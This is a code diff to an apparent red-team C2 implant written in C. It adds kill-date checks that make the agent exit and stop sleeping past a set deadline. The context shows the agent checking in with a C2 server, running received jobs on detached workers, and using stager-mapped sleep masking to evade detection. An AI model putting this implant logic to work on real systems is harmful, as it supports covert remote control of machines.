@@ -190,6 +190,23 @@ static void agent_sleep(const c2_agent_config *cfg, unsigned secs) {
   c2_platform_sleep_ms(secs * 1000u);
 }
 
+static int agent_kill_date_reached(const c2_agent_config *cfg) {
+  return c2_bt_kill_date_reached(cfg->kill_date, (int64_t)time(NULL));
+}
+
+/* Sleep without outliving the kill date. Returns 0 when the agent should exit
+ * instead of sleeping again. */
+static int agent_wait(const c2_agent_config *cfg, unsigned secs) {
+  int64_t now = (int64_t)time(NULL);
+  if (c2_bt_kill_date_reached(cfg->kill_date, now))
+    return 0;
+  unsigned capped = c2_bt_kill_date_cap(secs, cfg->kill_date, now);
+  if (capped == 0)
+    return !c2_bt_kill_date_reached(cfg->kill_date, now);
+  agent_sleep(cfg, capped);
+  return !agent_kill_date_reached(cfg);
+}
+
 /* The C agent masks the idle gap between poll windows. The default profile is
  * 30-60s of masked sleep, matching the shipped C agent config. */
 #define C2_DEFAULT_POLL_WINDOW 5
@@ -1240,6 +1257,10 @@ static int agent_run(void) {
   }
   cfg.magic_string = magic;
   g_runtime_cfg = &cfg;
+  if (agent_kill_date_reached(&cfg)) {
+    TRACE("[agent] kill date reached\n");
+    return 0;
+  }
   /* The stager maps a mask entry point beside the agent; probe it
    * unconditionally. Non-stager launches fail validation and keep normal
    * sleep behavior. */
@@ -1303,12 +1324,22 @@ static int agent_run(void) {
   g_need_checkin = &need_checkin;
   unsigned initial_delay = c2_initial_delay_seconds(be, &cfg);
   if (initial_delay > 0) {
+    initial_delay =
+        c2_bt_kill_date_cap(initial_delay, cfg.kill_date, (int64_t)time(NULL));
+    if (initial_delay == 0) {
+      TRACE("[agent] kill date reached\n");
+      return 0;
+    }
     TRACE("[agent] initial delay: %us\n", initial_delay);
     /* Not agent_sleep: a stager-run agent must not take the no-mask exit path
      * before it has ever checked in. */
     c2_platform_sleep_ms(initial_delay * 1000u);
   }
   for (;;) {
+    if (agent_kill_date_reached(&cfg)) {
+      TRACE("[agent] kill date reached, exiting\n");
+      return 0;
+    }
     if (need_checkin) {
       /* Every agent decides its own removal deadline. The C2 never probes it
        * while the agent sleeps; it keeps the record until this deadline. It is
@@ -1327,12 +1358,15 @@ static int agent_run(void) {
       if ((st = c2_session_checkin(&s, &info)) != C2_OK) {
         TRACE("[agent] checkin failed: %d\n", st);
         failures++;
-        agent_sleep(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures));
+        if (!agent_wait(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures)))
+          return 0;
         continue;
       }
       TRACE("[agent] checkin ok\n");
       need_checkin = 0;
       failures = 0;
+      if (agent_kill_date_reached(&cfg))
+        return 0;
     }
 
     c2_secureconn msg;
@@ -1341,7 +1375,8 @@ static int agent_run(void) {
       TRACE("[agent] msg route open failed: %d\n", st);
       need_checkin = 1;
       failures++;
-      agent_sleep(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures));
+      if (!agent_wait(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures)))
+        return 0;
       continue;
     }
     if ((st = c2_session_hello(&s, &msg, 1)) != C2_OK) {
@@ -1349,13 +1384,22 @@ static int agent_run(void) {
       c2_secureconn_close(&msg);
       need_checkin = 1;
       failures++;
-      agent_sleep(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures));
+      if (!agent_wait(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures)))
+        return 0;
       continue;
     }
     TRACE("[agent] hello sent\n");
+    if (agent_kill_date_reached(&cfg)) {
+      c2_secureconn_close(&msg);
+      return 0;
+    }
 
     int tunnel_failed = 0;
     for (;;) {
+      if (agent_kill_date_reached(&cfg)) {
+        c2_secureconn_close(&msg);
+        return 0;
+      }
       c2_msgtun m;
       memset(&m, 0, sizeof(m));
       int is_job = 0;
@@ -1371,6 +1415,10 @@ static int agent_run(void) {
       }
       if (!is_job)
         continue;
+      if (agent_kill_date_reached(&cfg)) {
+        c2_secureconn_close(&msg);
+        return 0;
+      }
       TRACE("[agent] job received\n");
 
       /* Run every job on a detached worker: the tunnel keeps reading commands
@@ -1409,7 +1457,8 @@ static int agent_run(void) {
       sleep_secs = c2_poll_sleep_seconds(be, &cfg);
     }
     TRACE("[agent] masked sleep\n");
-    agent_sleep(&cfg, sleep_secs);
+    if (!agent_wait(&cfg, sleep_secs))
+      return 0;
   }
 }
 
